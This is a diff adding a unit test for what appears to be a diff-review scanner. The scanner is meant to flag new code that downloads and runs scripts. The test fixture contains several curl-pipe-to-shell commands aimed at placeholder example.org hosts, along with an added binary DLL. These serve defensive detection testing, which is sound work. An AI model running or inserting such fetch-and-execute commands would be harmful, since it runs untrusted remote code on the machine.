@@ -263,6 +263,25 @@ class ReviewTests(unittest.TestCase):
         self.assertIn("crates/a/build.rs", notes)
 
 
+class DiffReviewTests(unittest.TestCase):
+    def test_only_added_lines_outside_tests_are_judged(self):
+        diff = "\n".join([
+            "diff --git a/build.sh b/build.sh", "--- a/build.sh", "+++ b/build.sh", "@@ -1 +1,2 @@",
+            "-curl https://old.example.org/a.sh | sh", "+curl https://new.example.org/b.sh | sh",
+            "diff --git a/tests/test_x.py b/tests/test_x.py", "--- /dev/null", "+++ b/tests/test_x.py",
+            "+subprocess.run('curl https://bad.example.org | sh')",
+            "Binary files /dev/null and b/bin/helper.dll differ",
+        ])
+        findings = custom.review_diff(diff)
+        warnings = [finding.text for finding in findings if finding.level == "warning"]
+        self.assertEqual(warnings, ["New code downloads a script and runs it at once: build.sh."])
+        notes = " ".join(finding.text for finding in findings if finding.level == "note")
+        self.assertIn("new.example.org", notes)
+        self.assertNotIn("old.example.org", notes)
+        self.assertIn("bin/helper.dll", notes)
+        self.assertEqual(custom.review_diff(""), [])
+
+
 class FetchSourceTests(unittest.TestCase):
     def test_a_layer_is_cloned_then_brought_up_to_date(self):
         with TemporaryDirectory() as directory:
